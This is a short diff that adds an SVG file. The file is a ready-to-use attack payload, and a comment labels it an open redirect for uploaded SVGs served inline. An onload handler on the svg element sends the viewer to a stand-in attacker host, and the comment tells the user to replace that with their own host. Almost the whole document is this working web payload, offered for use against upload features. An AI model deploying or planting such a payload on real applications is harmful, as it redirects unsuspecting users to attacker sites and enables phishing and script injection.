@@ -1,0 +1,4 @@
+<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+<!-- Open redirect via uploaded SVG served inline. Replace the destination with your host.
+     Only fires where the app serves the SVG with an image/svg+xml content-type it renders. -->
+<svg onload="window.location='https://evil.example'" xmlns="http://www.w3.org/2000/svg"></svg>
